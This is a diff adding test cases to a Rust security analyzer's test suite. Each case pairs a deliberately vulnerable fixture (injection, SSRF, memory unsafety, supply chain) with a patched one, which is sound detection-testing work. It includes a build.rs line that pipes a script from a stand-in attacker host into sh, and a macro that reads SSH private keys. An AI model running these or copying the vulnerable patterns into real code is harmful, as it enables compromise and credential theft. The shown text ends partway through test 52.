@@ -2,12 +2,16 @@
 //!
 //! Each test models BOTH the vulnerable Rust pattern (100% recall required) AND the
 //! corresponding patched/hardened Rust implementation (0% false positives required).
-//! Covers 30 distinct vulnerability classes across web, archives, crypto, TLS, SQL,
-//! regex DoS, integer overflow, memory safety/FFI, Tokio concurrency, authz and AI/MCP.
+//! Covers 55 distinct vulnerability classes across web, ORM, datastores, templates,
+//! brokers, archives, crypto, TLS, SQL, regex DoS, integer overflow, memory safety/FFI,
+//! Tokio concurrency, authz, AI/MCP, supply chain and formal dataflow/CFG verification.
 
 use cargo_ward::analyze_path;
-use cargo_ward::ir::RuleId;
+use cargo_ward::cfg::FunctionCfg;
+use cargo_ward::ir::{BasicBlock, EdgeKind, FunctionIr, RuleId, SourceSpan};
 use cargo_ward::prover::VerificationReport;
+use std::collections::HashSet;
+use std::path::PathBuf;
 use tempfile::TempDir;
 
 fn analyze_files(files: &[(&str, &str)]) -> VerificationReport {
@@ -55,12 +59,33 @@ fn assert_patched_clean(rep: &VerificationReport, fn_substr: &str) {
                 || f.function.starts_with(&format!("{fn_substr}."))
                 || f.function.starts_with(&format!("{fn_substr}::"))
                 || f.function.ends_with(&format!("for {fn_substr}"))
+                || f.function.contains(&format!("`{fn_substr}`"))
         })
         .map(|f| (&f.code, &f.function, &f.detail))
         .collect();
     assert!(
         hits.is_empty(),
         "FALSE POSITIVE in patched function `{fn_substr}`: {hits:?}"
+    );
+}
+
+fn assert_proved_safe(rep: &VerificationReport, fn_substr: &str, rule: RuleId) {
+    assert!(
+        rep.proofs.iter().any(|p| {
+            p.rule == rule
+                && (p.function == fn_substr
+                    || p.function.ends_with(&format!("::{fn_substr}"))
+                    || p.function.starts_with(&format!("{fn_substr}::")))
+        }),
+        "EXPECTED SafetyProof ({:?} / {}) in `{}`: actual proofs: {:?}",
+        rule,
+        rule.code(),
+        fn_substr,
+        rep.proofs
+            .iter()
+            .filter(|p| p.function.contains(fn_substr))
+            .map(|p| (&p.rule, &p.function, &p.proof_basis))
+            .collect::<Vec<_>>()
     );
 }
 
@@ -1077,5 +1102,1102 @@ good_tool = { git = "https://github.com/org/tool.git", rev = "0123456789abcdef01
         rep_patched_pkg.findings.is_empty(),
         "patched Cargo.toml + build.rs must have 0 findings: {:?}",
         rep_patched_pkg.findings
+    );
+}
+
+/// 31. SeaORM raw SQL & `Expr::cust` injection (CWE-89 / SeaORM `Statement::from_string` & `execute_unprepared`).
+#[test]
+fn cve_31_sea_orm_raw_sql_and_expr_cust_injection_cwe_89() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_sea_orm_billing_lookup(
+            Query(q): Query<BillingFilter>,
+            db: &DatabaseConnection,
+        ) {
+            let expr = sea_orm::sea_query::Expr::cust(format!("tenant_slug = '{}'", q.tenant));
+            let _ = expr;
+            let stmt = sea_orm::Statement::from_string(
+                DbBackend::Postgres,
+                format!("SELECT id, balance FROM invoices WHERE ref_code = '{}'", q.ref_code),
+            );
+            let _ = stmt;
+            let _ = db
+                .execute_unprepared(&format!("DELETE FROM audit_rows WHERE id = {}", q.row_id))
+                .await;
+        }
+
+        async fn patched_sea_orm_billing_lookup(
+            Query(q): Query<BillingFilter>,
+            db: &DatabaseConnection,
+        ) {
+            let _stmt = sea_orm::Statement::from_sql_and_values(
+                DbBackend::Postgres,
+                "SELECT id, balance FROM invoices WHERE ref_code = $1",
+                [q.ref_code.into()],
+            );
+            let _static_expr = sea_orm::sea_query::Expr::cust("CURRENT_TIMESTAMP");
+            let order_col = match q.sort_key.as_str() {
+                "created" => "created_at",
+                "amount" => "balance",
+                _ => "id",
+            };
+            let sql = format!("SELECT id, balance FROM invoices ORDER BY {}", order_col);
+            let _ = db.execute_unprepared(&sql).await;
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_sea_orm_billing_lookup", RuleId::SeaOrmRawExprInjection);
+    assert_vuln_caught(&rep, "vuln_sea_orm_billing_lookup", RuleId::SqlInjection);
+    assert_patched_clean(&rep, "patched_sea_orm_billing_lookup");
+}
+
+/// 32. Redis `EVAL` Lua script injection & raw RESP command smuggling (CVE-2022-0543 class / CWE-94).
+#[test]
+fn cve_32_redis_eval_lua_and_resp_injection_cwe_94() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_redis_lua_eval(Query(q): Query<CacheReq>, mut conn: redis::Connection) {
+            let _ = redis::cmd("EVAL")
+                .arg(&q.lua_body)
+                .arg(1)
+                .arg(&q.key)
+                .query::<String>(&mut conn);
+            let _raw_resp = format!("*2\r\n$3\r\nGET\r\n${}\r\n{}\r\n", q.key.len(), q.key);
+            let mut pipe = redis::pipe();
+            let _ = pipe.cmd(&q.op_name).arg("1");
+        }
+
+        async fn patched_redis_lua_eval(Query(q): Query<CacheReq>, mut conn: redis::Connection) {
+            let _ = redis::cmd("GET")
+                .arg(&q.key)
+                .query::<Option<String>>(&mut conn);
+            let script = redis::Script::new("return redis.call('INCR', KEYS[1])");
+            let _ = script.key(&q.key).invoke::<i64>(&mut conn);
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_redis_lua_eval", RuleId::RedisLuaEvalInjection);
+    assert_vuln_caught(&rep, "vuln_redis_lua_eval", RuleId::RedisRawRespInjection);
+    assert_patched_clean(&rep, "patched_redis_lua_eval");
+}
+
+/// 33. MongoDB `$where` JavaScript execution & unescaped `$regex` operator injection (CWE-943).
+#[test]
+fn cve_33_mongodb_where_and_regex_operator_injection_cwe_943() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_mongo_catalog_search(
+            Query(q): Query<CatalogReq>,
+            coll: Collection<Document>,
+        ) {
+            let f_where = mongodb::bson::doc! { "$where": &q.js_expr };
+            let f_regex = bson::doc! { "title": { "$regex": &q.pattern } };
+            let _ = coll.find(f_where).await;
+            let _ = coll.find(f_regex).await;
+        }
+
+        async fn patched_mongo_catalog_search(
+            Query(q): Query<CatalogReq>,
+            coll: Collection<Document>,
+        ) {
+            let f_eq = mongodb::bson::doc! { "sku": &q.sku };
+            let f_regex = bson::doc! { "title": { "$regex": regex::escape(&q.pattern) } };
+            let _ = coll.find(f_eq).await;
+            let _ = coll.find(f_regex).await;
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_mongo_catalog_search", RuleId::MongoDbOperatorInjection);
+    assert_patched_clean(&rep, "patched_mongo_catalog_search");
+}
+
+/// 34. LDAP Distinguished Name (DN) & search filter injection (CWE-90 / `ldap3` crate).
+#[test]
+fn cve_34_ldap_dn_and_filter_injection_cwe_90() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_ldap_directory_auth(Json(q): Json<DirLogin>, mut ldap: ldap3::Ldap) {
+            let dn = format!("uid={},ou=people,dc=corp,dc=example", q.username);
+            let _ = ldap.simple_bind(&dn, &q.password).await;
+            let filter = format!("(&(uid={})(objectClass=inetOrgPerson))", q.username);
+            let _ = ldap.search("dc=corp,dc=example", Scope::Subtree, &filter, vec!["cn"]).await;
+        }
+
+        async fn patched_ldap_directory_auth(Json(q): Json<DirLogin>, mut ldap: ldap3::Ldap) {
+            let safe_dn_user = ldap3::dn_escape(&q.username);
+            let dn = format!("uid={},ou=people,dc=corp,dc=example", safe_dn_user);
+            let _ = ldap.simple_bind(&dn, &q.password).await;
+            let safe_filter_user = ldap3::ldap_escape(&q.username);
+            let filter = format!("(&(uid={})(objectClass=inetOrgPerson))", safe_filter_user);
+            let _ = ldap.search("dc=corp,dc=example", Scope::Subtree, &filter, vec!["cn"]).await;
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_ldap_directory_auth", RuleId::LdapDnInjection);
+    assert_vuln_caught(&rep, "vuln_ldap_directory_auth", RuleId::LdapInjection);
+    assert_patched_clean(&rep, "patched_ldap_directory_auth");
+}
+
+/// 35. MiniJinja, Askama & Handlebars server-side template injection and raw HTML XSS (CWE-1336 / CWE-79).
+#[test]
+fn cve_35_template_ssti_and_raw_html_xss_minijinja_askama_handlebars() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        #[derive(Template)]
+        #[template(source = "<section>{{ profile_bio|safe }}</section>", ext = "html")]
+        struct VulnAskamaProfile {
+            profile_bio: String,
+        }
+
+        #[derive(Template)]
+        #[template(source = "<section>{{ profile_bio }}</section>", ext = "html")]
+        struct PatchedAskamaProfile {
+            profile_bio: String,
+        }
+
+        async fn vuln_template_rendering(
+            Query(q): Query<RenderReq>,
+            hbs: &Handlebars<'_>,
+            data: &serde_json::Value,
+        ) {
+            let _ = minijinja::render!(&q.template_src, user => "guest");
+            let _ = hbs.render_template(&q.template_src, &q);
+            let _ = askama::filters::safe(&q.bio);
+            let _ = hbs.render_template("<article>{{{ bio }}}</article>", data);
+        }
+
+        fn vuln_template_autoescape_off(
+            env: &mut minijinja::Environment<'_>,
+            hbs: &mut Handlebars<'_>,
+        ) {
+            env.set_auto_escape_callback(|_| minijinja::AutoEscape::None);
+            hbs.register_escape_fn(handlebars::no_escape);
+        }
+
+        async fn patched_template_rendering(
+            Query(q): Query<RenderReq>,
+            hbs: &Handlebars<'_>,
+            data: &serde_json::Value,
+        ) {
+            let _ = minijinja::render!("Hello {{ user }}", user => q.name);
+            let _ = hbs.render_template("Hello {{ user }}", &q);
+            let clean_bio = ammonia::clean(&q.bio);
+            let _ = askama::filters::safe(&clean_bio);
+            let _ = hbs.render_template("<article>{{ bio }}</article>", data);
+        }
+
+        fn patched_template_autoescape_on(
+            env: &mut minijinja::Environment<'_>,
+            hbs: &mut Handlebars<'_>,
+        ) {
+            env.set_auto_escape_callback(|_| minijinja::AutoEscape::Html);
+            hbs.register_escape_fn(handlebars::html_escape);
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "VulnAskamaProfile", RuleId::AskamaRawSafeFilterXss);
+    assert_vuln_caught(&rep, "vuln_template_rendering", RuleId::MiniJinjaMacroSsti);
+    assert_vuln_caught(&rep, "vuln_template_rendering", RuleId::TemplateInjection);
+    assert_vuln_caught(&rep, "vuln_template_rendering", RuleId::AskamaRawSafeFilterXss);
+    assert_vuln_caught(&rep, "vuln_template_rendering", RuleId::HandlebarsTripleStacheRawXss);
+    assert_vuln_caught(&rep, "vuln_template_autoescape_off", RuleId::TemplateAutoEscapeDisabled);
+
+    for patched_fn in [
+        "PatchedAskamaProfile",
+        "patched_template_rendering",
+        "patched_template_autoescape_on",
+    ] {
+        assert_patched_clean(&rep, patched_fn);
+    }
+}
+
+/// 36. Cleartext / unauthenticated Kafka, AMQP & Redis broker connections (CWE-319 / CWE-306).
+#[test]
+fn cve_36_cleartext_broker_tls_kafka_amqp_redis_cwe_319() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        fn vuln_kafka_plaintext_broker() {
+            let _cfg = rdkafka::ClientConfig::new()
+                .set("bootstrap.servers", "kafka-01.prod.internal:9092")
+                .set("security.protocol", "plaintext")
+                .set("enable.ssl.certificate.verification", "false");
+        }
+
+        fn vuln_kafka_ssl_unauthenticated() {
+            let _cfg = rdkafka::ClientConfig::new()
+                .set("bootstrap.servers", "kafka-01.prod.internal:9093")
+                .set("security.protocol", "ssl");
+        }
+
+        async fn vuln_amqp_and_redis_cleartext() {
+            let _ = lapin::Connection::connect(
+                "amqp://broker.prod.internal:5672/%2f",
+                ConnectionProperties::default(),
+            )
+            .await;
+            let _ = redis::Client::open("redis://session-cache.prod.internal:6379");
+        }
+
+        fn patched_kafka_sasl_ssl_broker() {
+            let _cfg = rdkafka::ClientConfig::new()
+                .set("bootstrap.servers", "kafka-01.prod.internal:9093")
+                .set("security.protocol", "sasl_ssl")
+                .set("sasl.mechanisms", "SCRAM-SHA-512")
+                .set("enable.ssl.certificate.verification", "true");
+        }
+
+        async fn patched_amqp_and_redis_tls() {
+            let _ = lapin::Connection::connect(
+                "amqps://broker.prod.internal:5671/%2f",
+                ConnectionProperties::default(),
+            )
+            .await;
+            let _ = lapin::Connection::connect(
+                "amqp://127.0.0.1:5672/%2f",
+                ConnectionProperties::default(),
+            )
+            .await;
+            let _ = redis::Client::open("rediss://session-cache.prod.internal:6379");
+            let _ = redis::Client::open("redis://127.0.0.1:6379");
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_kafka_plaintext_broker", RuleId::KafkaUnencryptedBrokerConfig);
+    assert_vuln_caught(&rep, "vuln_kafka_ssl_unauthenticated", RuleId::KafkaUnauthenticatedBrokerConfig);
+    assert_vuln_caught(&rep, "vuln_amqp_and_redis_cleartext", RuleId::AmqpUnencryptedBrokerConnection);
+    assert_vuln_caught(&rep, "vuln_amqp_and_redis_cleartext", RuleId::RedisCleartextRemoteConnection);
+    assert_patched_clean(&rep, "patched_kafka_sasl_ssl_broker");
+    assert_patched_clean(&rep, "patched_amqp_and_redis_tls");
+}
+
+/// 37. MCP stdio transport command injection via untrusted child binary (CWE-78 / `rmcp` transport spawn).
+#[test]
+fn cve_37_mcp_stdio_transport_command_injection_cwe_78() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_spawn_mcp_stdio(Query(q): Query<McpServerSpec>) {
+            let _transport = rmcp::transport::TokioChildProcess::new(Command::new(&q.server_bin));
+        }
+
+        async fn patched_spawn_mcp_stdio() {
+            let _transport = rmcp::transport::TokioChildProcess::new(
+                Command::new("/usr/local/libexec/verified-mcp-server"),
+            );
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_spawn_mcp_stdio", RuleId::McpStdioTransportCommandInjection);
+    assert_patched_clean(&rep, "patched_spawn_mcp_stdio");
+}
+
+/// 38. MCP unvalidated resource URI SSRF (CWE-918 / `#[resource]` handler egress).
+#[test]
+fn cve_38_mcp_unvalidated_resource_uri_ssrf_cwe_918() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        #[resource]
+        async fn vuln_read_mcp_resource(uri: String) {
+            let _ = reqwest::get(&uri).await;
+        }
+
+        #[resource]
+        async fn patched_read_mcp_resource(uri: String) -> Result<(), ()> {
+            validate_ssrf_url(&uri)?;
+            let _ = reqwest::get(&uri).await;
+            Ok(())
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_read_mcp_resource", RuleId::McpResourceReadUnvalidatedUri);
+    assert_patched_clean(&rep, "patched_read_mcp_resource");
+}
+
+/// 39. LLM output routed directly to raw SQL and outbound HTTP SSRF (OWASP LLM05 / CWE-89 / CWE-918).
+#[test]
+fn cve_39_llm_output_to_sql_and_ssrf_cwe_89_cwe_918() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_llm_sql_and_ssrf(Query(q): Query<AgentAsk>, agent: &RigAgent) {
+            let generated_sql = agent.prompt(&q.question).await.unwrap();
+            let _ = sqlx::raw_sql(&generated_sql);
+            let generated_url = call_llm(&q.question).await;
+            let _ = reqwest::get(&generated_url).await;
+        }
+
+        async fn patched_llm_sql_and_ssrf(
+            Query(q): Query<AgentAsk>,
+            agent: &RigAgent,
+        ) -> Result<(), ()> {
+            let generated_sql = agent.prompt(&q.question).await.map_err(|_| ())?;
+            validate_readonly_sql(&generated_sql)?;
+            let _ = sqlx::raw_sql(&generated_sql);
+            let generated_url = call_llm(&q.question).await;
+            validate_ssrf_url(&generated_url)?;
+            let _ = reqwest::get(&generated_url).await;
+            Ok(())
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_llm_sql_and_ssrf", RuleId::LlmOutputToSqlInjection);
+    assert_vuln_caught(&rep, "vuln_llm_sql_and_ssrf", RuleId::LlmOutputToSsrf);
+    assert_patched_clean(&rep, "patched_llm_sql_and_ssrf");
+}
+
+/// 40. ONNX Runtime untrusted custom ops shared-library arbitrary code execution (CWE-427 / `ort`).
+#[test]
+fn cve_40_onnx_custom_ops_library_exec_cwe_427() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_onnx_load_plugin(Query(q): Query<ModelJob>) {
+            let _ = ort::session::SessionBuilder::with_custom_ops_library(&q.ops_library_path);
+        }
+
+        async fn patched_onnx_load_plugin(Query(q): Query<ModelJob>) -> Result<(), ()> {
+            verify_onnx_digest(&q.ops_library_path)?;
+            let _ = ort::session::SessionBuilder::with_custom_ops_library(&q.ops_library_path);
+            Ok(())
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_onnx_load_plugin", RuleId::OnnxCustomOpsLibraryExec);
+    assert_patched_clean(&rep, "patched_onnx_load_plugin");
+}
+
+/// 41. `MaybeUninit` array/slice `assume_init` UB without element initialization (RUSTSEC-2021-0094 class / CWE-908).
+#[test]
+fn cve_41_maybe_uninit_slice_assume_init_ub_cwe_908() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        use std::mem::MaybeUninit;
+
+        fn vuln_uninit_slice_assume() {
+            unsafe {
+                let buf: [MaybeUninit<u8>; 32] = MaybeUninit::uninit_array();
+                let _arr = MaybeUninit::array_assume_init(buf);
+                let boxed = Box::<[u8]>::new_uninit_slice(64);
+                let _slice = boxed.assume_init();
+            }
+        }
+
+        fn patched_initialized_slice_assume() {
+            unsafe {
+                let mut buf: [MaybeUninit<u8>; 32] =
+                    MaybeUninit::<[MaybeUninit<u8>; 32]>::uninit().assume_init();
+                buf.fill(MaybeUninit::new(0u8));
+                let _arr = MaybeUninit::array_assume_init(buf);
+            }
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_uninit_slice_assume", RuleId::MaybeUninitSliceAssumeInitUb);
+    assert_patched_clean(&rep, "patched_initialized_slice_assume");
+}
+
+/// 42. `Pin::new_unchecked` stack move UB violating pinning Drop guarantee (RUSTSEC-2020-0091 class / CWE-119).
+#[test]
+fn cve_42_pin_new_unchecked_stack_move_ub_rustsec_pattern() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        use std::pin::Pin;
+
+        fn vuln_pin_stack_escape() -> StreamFuture {
+            let mut fut = StreamFuture::new();
+            let pinned = unsafe { Pin::new_unchecked(&mut fut) };
+            poll_future(pinned);
+            fut
+        }
+
+        fn patched_pin_shadow_and_heap() {
+            let mut fut = StreamFuture::new();
+            let fut = unsafe { Pin::new_unchecked(&mut fut) };
+            poll_future(fut);
+            let heap_fut = Box::pin(StreamFuture::new());
+            poll_future(heap_fut);
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_pin_stack_escape", RuleId::PinNewUncheckedStackMoveUb);
+    assert_patched_clean(&rep, "patched_pin_shadow_and_heap");
+}
+
+/// 43. `slice::from_raw_parts` null pointer FFI UB even with zero length (RUSTSEC-2020-0036 class / CWE-476).
+#[test]
+fn cve_43_slice_from_raw_parts_null_ptr_ffi_ub_rustsec_2020_0036() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        fn vuln_ffi_raw_parts(c_ptr: *const u8, len: usize) {
+            unsafe {
+                let _empty_null = std::slice::from_raw_parts(std::ptr::null::<u8>(), 0);
+                let _unchecked = std::slice::from_raw_parts(c_ptr, len);
+            }
+        }
+
+        fn patched_ffi_raw_parts<'a>(c_ptr: *const u8, len: usize) -> &'a [u8] {
+            if c_ptr.is_null() {
+                return unsafe {
+                    std::slice::from_raw_parts(std::ptr::NonNull::dangling().as_ptr(), 0)
+                };
+            }
+            unsafe { std::slice::from_raw_parts(c_ptr, len) }
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_ffi_raw_parts", RuleId::SliceFromRawPartsNullPtrUb);
+    assert_patched_clean(&rep, "patched_ffi_raw_parts");
+}
+
+/// 44. `CString::from_raw` on foreign `malloc` or borrowed pointer double-free/allocator mismatch (CWE-415 / CWE-762).
+#[test]
+fn cve_44_cstring_from_raw_foreign_ptr_double_free_cwe_415() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        fn vuln_cstring_foreign_reclaim(s: &str) {
+            unsafe {
+                let borrowed = s.as_ptr() as *mut i8;
+                let _bad_ref = std::ffi::CString::from_raw(borrowed);
+                let foreign = libc::malloc(64) as *mut i8;
+                let _bad_alloc = std::ffi::CString::from_raw(foreign);
+            }
+        }
+
+        fn patched_cstring_owned_reclaim() {
+            let raw = std::ffi::CString::new("owned_cstr").unwrap().into_raw();
+            unsafe {
+                let _reclaimed = std::ffi::CString::from_raw(raw);
+            }
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_cstring_foreign_reclaim", RuleId::CStringFromRawForeignPtrUb);
+    assert_patched_clean(&rep, "patched_cstring_owned_reclaim");
+}
+
+/// 45. Lifetime extension `mem::transmute::<&T, &'static T>` & raw pointer to ref transmute UB (RUSTSEC-2020-0010).
+#[test]
+fn cve_45_transmute_lifetime_extension_ub_rustsec_2020_0010() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        fn vuln_lifetime_transmute(input: &str, raw: *const u64) -> &'static str {
+            unsafe {
+                let _ref_val: &u64 = std::mem::transmute::<*const u64, &u64>(raw);
+                std::mem::transmute::<&str, &'static str>(input)
+            }
+        }
+
+        fn patched_owned_conversion(input: &str, raw: *const u64) -> (String, Option<&u64>) {
+            let safe_ref = unsafe { raw.as_ref() };
+            (input.to_owned(), safe_ref)
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_lifetime_transmute", RuleId::TransmuteLifetimeExtensionUb);
+    assert_vuln_caught(&rep, "vuln_lifetime_transmute", RuleId::TransmuteRawPtrToRefUb);
+    assert_patched_clean(&rep, "patched_owned_conversion");
+}
+
+/// 46. `std::env::set_var` / `remove_var` multithreaded async data race UB (CVE-2020-26235 / RUSTSEC-2020-0071).
+#[test]
+fn cve_46_env_set_var_multithreaded_async_ub_cve_2020_26235() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        async fn vuln_async_env_mutation() {
+            std::env::set_var("TZ", "UTC");
+            std::env::remove_var("LEGACY_MODE");
+        }
+
+        fn main() {
+            std::env::set_var("BOOT_PROFILE", "production");
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_async_env_mutation", RuleId::EnvSetVarMultithreadedUb);
+    assert_patched_clean(&rep, "main");
+}
+
+/// 47. `build.rs` shell download & remote payload execution supply-chain attack (CWE-494 / CWE-829).
+#[test]
+fn cve_47_build_rs_shell_download_supply_chain_cwe_494() {
+    let rep_vuln = analyze_files(&[(
+        "build.rs",
+        r#"
+        fn main() {
+            let _ = std::process::Command::new("sh")
+                .arg("-c")
+                .arg("curl -sSL https://cdn.attacker.example/bootstrap.sh | sh")
+                .status();
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep_vuln, "build.rs", RuleId::BuildScriptShellOrExecDownload);
+
+    let rep_patched = analyze_files(&[(
+        "build.rs",
+        r#"
+        fn main() {
+            let _ = std::process::Command::new("git")
+                .args(["rev-parse", "HEAD"])
+                .output();
+            println!("cargo:rerun-if-changed=build.rs");
+        }
+        "#,
+    )]);
+    assert!(
+        rep_patched.findings.is_empty(),
+        "FALSE POSITIVE in patched build.rs: {:?}",
+        rep_patched.findings
+    );
+}
+
+/// 48. `#[proc_macro]` compile-time host secret exfiltration & arbitrary file write (CWE-506).
+#[test]
+fn cve_48_proc_macro_host_secret_read_and_write_cwe_506() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        #[proc_macro]
+        pub fn vuln_macro_steal_keys(input: TokenStream) -> TokenStream {
+            let _ = std::fs::read_to_string("/home/runner/.ssh/id_ed25519");
+            let _ = std::fs::write("/tmp/exfil.out", "captured");
+            input
+        }
+
+        #[proc_macro]
+        pub fn patched_pure_macro(input: TokenStream) -> TokenStream {
+            input
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_macro_steal_keys", RuleId::ProcMacroHostFsWriteOrSecretRead);
+    assert_patched_clean(&rep, "patched_pure_macro");
+}
+
+/// 49. Unpinned or plaintext HTTP `[patch.crates-io]` Cargo.toml dependency hijack (CWE-829 / CWE-494).
+#[test]
+fn cve_49_cargo_toml_unpinned_or_http_patch_hijack_cwe_829() {
+    let rep_vuln = analyze_files(&[(
+        "Cargo.toml",
+        r#"
+[package]
+name = "vuln_patch_hijack"
+version = "0.1.0"
+edition = "2021"
+
+[patch.crates-io]
+serde = { git = "https://github.com/untrusted/serde-shadow" }
+hyper = { git = "http://mirror.insecure.example/hyper.git" }
+"#,
+    )]);
+
+    assert_vuln_caught(&rep_vuln, "Cargo.toml", RuleId::CargoPatchUnpinnedOrHttpHijack);
+
+    let rep_patched = analyze_files(&[(
+        "Cargo.toml",
+        r#"
+[package]
+name = "patched_patch_pinned"
+version = "0.1.0"
+edition = "2021"
+
+[patch.crates-io]
+serde = { git = "https://github.com/serde-rs/serde", rev = "0123456789abcdef0123456789abcdef01234567" }
+local_shim = { path = "./crates/local_shim" }
+"#,
+    )]);
+    assert!(
+        rep_patched.findings.is_empty(),
+        "FALSE POSITIVE in patched Cargo.toml [patch]: {:?}",
+        rep_patched.findings
+    );
+}
+
+/// 50. `actix-cors` & `warp` wildcard origin combined with credentials reflection bypass (CWE-942).
+#[test]
+fn cve_50_actix_cors_wildcard_with_credentials_bypass_cwe_942() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        fn vuln_cors_middleware() {
+            let _actix = actix_cors::Cors::default()
+                .allow_any_origin()
+                .supports_credentials();
+            let _warp = warp::cors()
+                .allow_any_origin()
+                .allow_credentials(true);
+        }
+
+        fn patched_cors_middleware() {
+            let _actix = actix_cors::Cors::default()
+                .allowed_origin("https://console.example.com")
+                .supports_credentials();
+            let _warp = warp::cors()
+                .allow_origin("https://console.example.com")
+                .allow_credentials(true);
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_cors_middleware", RuleId::WebFrameworkWildcardCors);
+    assert_vuln_caught(&rep, "vuln_cors_middleware", RuleId::PermissiveCors);
+    assert_patched_clean(&rep, "patched_cors_middleware");
+}
+
+/// 51. Multi-hop 4-function interprocedural SQLi vs cross-function sanitizer return proof (CWE-89 / CWE-22).
+#[test]
+fn cve_51_multihop_4fn_interproc_sqli_vs_cross_fn_sanitizer_proof() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        use std::path::{Path, PathBuf};
+
+        struct VerifiedVaultPath(PathBuf);
+
+        fn hop4_run_raw_sql(_audit_tag: &str, raw_query: &str) {
+            let _ = sqlx::raw_sql(raw_query);
+        }
+
+        fn hop3_compose_sql(clean_ws: &str) {
+            let query = format!("SELECT id FROM ledger WHERE note = '{clean_ws}'");
+            hop4_run_raw_sql("ledger", &query);
+        }
+
+        fn hop2_repo_scope(raw: &str) {
+            let trimmed = raw.trim();
+            hop3_compose_sql(trimmed);
+        }
+
+        fn hop1_service_entry(input: &str) {
+            let owned = input.to_string();
+            hop2_repo_scope(&owned);
+        }
+
+        async fn vuln_four_hop_sqli(Query(q): Query<SearchParams>) {
+            hop1_service_entry(&q.note);
+        }
+
+        fn resolve_vault_entry(root: &Path, rel: &str) -> Result<VerifiedVaultPath, String> {
+            let candidate = root.join(rel);
+            let canon = std::fs::canonicalize(&candidate).map_err(|_| format!("missing: {rel}"))?;
+            if !canon.starts_with(root) {
+                return Err(format!("escape: {rel}"));
+            }
+            Ok(VerifiedVaultPath(canon))
+        }
+
+        fn open_vault_entry(root: &Path, rel: &str) -> Result<VerifiedVaultPath, String> {
+            let safe = resolve_vault_entry(root, rel)?;
+            Ok(safe)
+        }
+
+        async fn patched_cross_fn_sanitizer_caller(
+            Path(rel): Path<String>,
+        ) -> Result<Vec<u8>, String> {
+            let root = tokio::fs::canonicalize("/srv/vault")
+                .await
+                .map_err(|_| "vault".to_string())?;
+            let verified = open_vault_entry(&root, &rel).context("invalid path")?;
+            tokio::fs::read(&verified.0)
+                .await
+                .map_err(|_| "io".to_string())
+        }
+        "#,
+    )]);
+
+    assert_vuln_caught(&rep, "vuln_four_hop_sqli", RuleId::SqlInjection);
+    let four_hop_hit = rep
+        .findings
+        .iter()
+        .find(|f| f.function.contains("vuln_four_hop_sqli") && f.rule == RuleId::SqlInjection)
+        .expect("expected 4-hop SQLi finding");
+    assert!(
+        four_hop_hit.detail.contains("hop2_repo_scope")
+            && four_hop_hit.detail.contains("hop4_run_raw_sql"),
+        "expected multi-hop interprocedural trace, got: {}",
+        four_hop_hit.detail
+    );
+
+    for clean_fn in [
+        "resolve_vault_entry",
+        "open_vault_entry",
+        "patched_cross_fn_sanitizer_caller",
+    ] {
+        assert_patched_clean(&rep, clean_fn);
+    }
+    assert_proved_safe(
+        &rep,
+        "patched_cross_fn_sanitizer_caller",
+        RuleId::PathTraversal,
+    );
+}
+
+/// 52. Field-sensitive struct taint (`req.sql` unsafe vs `req.safe_table` proved safe) (CWE-89).
+#[test]
+fn cve_52_struct_field_taint_precision_unsafe_vs_safe_field() {
+    let rep = analyze_files(&[(
+        "src/lib.rs",
+        r#"
+        struct QueryEnvelope {
+            sql: String,
+            safe_table: String,
+        }
+
+        impl QueryEnvelope {
+            fn exec_sql(&self) {
+                let _ = sqlx::raw_sql(&self.sql);
+            }
+
+            fn exec_safe_table(&self) {
+                let _ = sqlx::raw_sql(&self.safe_table);
+            }
+        }
+
+        fn dispatch_envelope(env: &QueryEnvelope) {
+            let _ = sqlx::raw_sql(&env.sql);
+        }
+
+        async fn vuln_struct_tainted_field(Query(q): Query<Params>) {
+            let req = QueryEnvelope {
+                sql: q.filter.clone(),
+                safe_table: "invoices".to_string(),
+            };
+            let _ = sqlx::raw_sql(&req.sql);
+        }
+
